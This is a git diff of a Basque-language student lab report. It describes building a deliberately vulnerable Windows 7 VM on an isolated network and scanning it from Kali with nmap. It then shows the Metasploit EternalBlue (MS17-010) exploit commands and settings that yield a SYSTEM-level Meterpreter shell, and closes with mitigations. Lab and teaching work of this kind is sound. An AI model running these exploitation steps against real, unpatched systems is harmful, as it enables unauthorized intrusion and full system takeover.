@@ -24,42 +24,68 @@ Lehenik eta behin, praktikan erabili ditugun bi makinen datu tekniko nagusiak la
 
 ---
 
-## 2. Sare Konfigurazioa eta Isolamendua (Kanpora irteerarik gabe)
+## 2. Sare Konfigurazioa eta Isolamendua
 
-Praktikak eskatzen duen bezala, makina zaurgarriak ezin du Internetera irteerarik izan, baina gure sare lokalean (LAN) eskuragarri egon behar du. Horretarako, VirtualBoxen sartu gara eta Windows 7 makinaren sare-egokitzailea **Barne-sarea (`intnet`)** moduan jarri dugu (Kali Linuxen ere gauza bera eginda):
+### 1. urratsa: VirtualBox sare-egokitzailea konfiguratu
+Makina birtualak kanpora (Internetera) irteerarik ez izateko, baina sare lokalean (LAN) ikusteko, VirtualBoxen sartu gara eta Windows 7 makinaren sare-egokitzailea **Barne-sarea (`intnet`)** moduan jarri dugu:
 
-![VirtualBox Sare Konfigurazioa](img/HACKING2-7.png)
+![1. captura - VirtualBox Sare Konfigurazioa](./img/HACKING2-7.png)
 
-Ondoren, Windows 7 barruan IP helbide estatikoa jarri diogu (`192.168.56.30`) eta **atebide lehenetsia (Default Gateway) hutsik** utzi dugu kanpora ez ateratzeko. Hori ondo dagoela ziurtatzeko, `cmd` ireki dugu eta bi komando exekutatu ditugu:
-* `ipconfig`: IPa eta maskara ondo daudela eta atebiderik ez dagoela ikusteko.
-* `ping 8.8.8.8`: Kanpora konektatzen saiatzean errore orokorra ematen duela eta paketeen % 100 galtzen dela frogatzeko.
+### 2. urratsa: IP estatikoa jarri eta kanpoko irteerarik ez dagoela egiaztatu
+Windows 7 barruan IP finkoa jarri diogu (`192.168.56.30`) eta **atebide lehenetsia (Default Gateway) hutsik** utzi dugu. `cmd` irekita `ipconfig` exekutatu dugu IPa ondo dagoela ikusteko, eta `ping 8.8.8.8` eginda paketeen % 100 galtzen dela frogatu dugu (kanpora ezin da atera):
 
-![IP Konfigurazioa eta Ping Egiaztapena](img/HACKING2-6.png)
+![2. captura - IP Konfigurazioa eta Ping Egiaztapena](./img/HACKING2-6.png)
 
-*(Oharra: Kali Linuxetik ping egitean Windows 7k erantzuteko, Windowsen Suebakia desaktibatu behar izan dugu).*
+*(Oharra: Kali Linuxetik ping egitean Windows 7k erantzuteko, Windowsen Suebakia desaktibatu dugu).*
 
 ---
 
 ## 3. Zerbitzuak eta Ahultasunak Prestatzen
 
-Makina benetan zaurgarria izateko eta atakatzeko aukera emateko, bi zerbitzu jarri ditugu martxan Windows 7an:
+### 3. urratsa: Web Zerbitzaria aktibatu (IIS 7.5 - 80/TCP portua)
+Kontrol Paneletik (*Windowsen eginbideak aktibatu edo desaktibatu*) **Internet Information Services (IIS)** instalatu dugu. Nabigatzailetik `http://localhost/` sartzean **HTTP 404.4** errore-mezu xehatua erakusten du, zerbitzariaren bertsioa eta barne-bide fisikoa (`C:\inetpub\wwwroot`) agerian utziz (*Information Disclosure*):
 
-### 3.1. Web Zerbitzaria (IIS 7.5 - 80/TCP portua)
-Kontrol Paneletik (*Windowsen eginbideak aktibatu edo desaktibatu*) **Internet Information Services (IIS)** instalatu dugu. Nabigatzailetik `http://localhost/` sartzean, zerbitzariak **HTTP 404.4** errore-mezu xehatua erakusten du. Hau ahultasun bat da (*Information Disclosure*), edozein erasotzaileri zerbitzariaren bertsio zehatza (IIS 7.5) eta karpeten barne-bide fisikoa (`C:\inetpub\wwwroot`) erakusten dizkiolako:
+![3. captura - IIS 7.5 Errore Xehatua](./img/HACKING2-8.png)
 
-![IIS 7.5 Errore Xehatua](img/HACKING2-8.png)
-
-### 3.2. Fitxategiak Partekatzeko Zerbitzua (SMBv1 - 445/TCP portua)
-Sare eta Partekatze Zentroan fitxategiak eta inprimagailuak partekatzeko aukera aktibatu dugu. Honek `445/TCP` portua irekitzen du **SMBv1** protokoloarekin. Gure Windows 7ak segurtasun-adabakirik instalatuta ez duenez, **MS17-010 (EternalBlue)** ahultasun kritikoa dauka irekita.
+### 4. urratsa: Fitxategiak partekatzeko zerbitzua (SMBv1 - 445/TCP portua)
+Sare eta Partekatze Zentroan fitxategiak eta inprimagailuak partekatzeko aukera aktibatu dugu. Horrela `445/TCP` portua irekita geratzen da **SMBv1** protokoloarekin, eta adabakirik ez duenez, **MS17-010 (EternalBlue)** ahultasuna du.
 
 ---
 
 ## 4. Auditoria eta Erasoa Kali Linuxetik
 
-Makina prest edukita, Kali Linuxera (`192.168.56.10`) pasa gara erasoa egitera eta dena funtzionatzen duela egiaztatzera.
+### 5. urratsa: Portuen eta zerbitzuen eskaneoa (`nmap -sV`)
+Kali Linuxetik (`192.168.56.10`) `nmap -sV -p 80,445 --script smb-vuln-ms17-010 192.168.56.30` exekutatu dugu. Bi portuak (`80/tcp` eta `445/tcp`) irekita daudela eta `ms17-010` ahultasuna daukala ikusten da:
 
-### 4.1. Portuen eta Zerbitzuen Eskaneoa (`nmap`)
-Lehenik, `nmap` erabili dugu biktimaren portuak eta zerbitzuen bertsioak ikusteko, eta aldi berean `smb-vuln-ms17-010` scripta pasa diogu:
+![4. captura - Nmap Zerbitzuen Eskaneoa](./img/HACKING2-2_2.png)
 
-```bash
-nmap -sV -p 80,445 --script smb-vuln-ms17-010 192.168.56.30
+### 6. urratsa: MS17-010 ahultasunaren egiaztapen zehatza
+`nmap -p 445 --script smb-vuln-ms17-010 192.168.56.30` komandoarekin ahultasunaren xehetasunak atera ditugu: `CVE-2017-0143` eta arrisku-maila altua (`Risk factor: HIGH`):
+
+![5. captura - Nmap MS17-010 Egiaztapena](./img/HACKING2-1_2.png)
+
+### 7. urratsa: Metasploit Framework abiarazi
+Ahultasuna baieztatuta, terminalean `msfconsole` komandoa exekutatu dugu Metasploit irekitzeko:
+
+![6. captura - Metasploit Hasiera](./img/HACKING2-3_2.png)
+
+### 8. urratsa: EternalBlue exploit-a konfiguratu eta jaurti
+`exploit/windows/smb/ms17_010_eternalblue` modulua hautatu dugu, biktimaren (`RHOSTS 192.168.56.30`) eta erasotzailearen (`LHOST 192.168.56.10`) IPak jarri ditugu eta `exploit` exekutatu dugu:
+
+![7. captura - Metasploit Exploit Konfigurazioa](./img/HACKING2-4_2.jpg)
+
+### 9. urratsa: Sistemaren kontrol osoa (`Meterpreter`)
+Exploit-a ondo atera ondoren (`WIN`), **Meterpreter** saioa ireki zaigu. Barruan `getuid` eta `sysinfo` exekutatu ditugu, eta Windows 7 makinan pribilegio gorenekin (`NT AUTHORITY\SYSTEM`) sartu garela frogatu dugu:
+
+![8. captura - Meterpreter Saioa eta Kontrol Osoa](./img/HACKING2-5_2.png)
+
+---
+
+## 5. Nola Babestu Sistema (Defentsa Neurriak)
+
+Erasoa egin ondoren, ahultasun hauek ixteko hartu beharreko neurriak hauek izango lirateke:
+
+1. **Segurtasun-eguneraketak instalatu:** Microsoften **MS17-010** adabakia aplikatu SMBv1-eko akatsa konpontzeko.
+2. **SMBv1 protokoloa desgaitu:** Protokolo zaharra eta arriskutsua denez, desgaitu eta SMBv2 edo SMBv3 bakarrik erabili.
+3. **Windows Suebakia aktibatu:** Suebakia martxan jarri eta `445/TCP` portura kanpotik datozen konexioak blokeatu.
+4. **IIS errore-mezuak mugatu:** Errore-orri pertsonalizatuak jarri, erabiltzaileei zerbitzariaren bertsioa edo barne-karpeten bideak ez erakusteko.
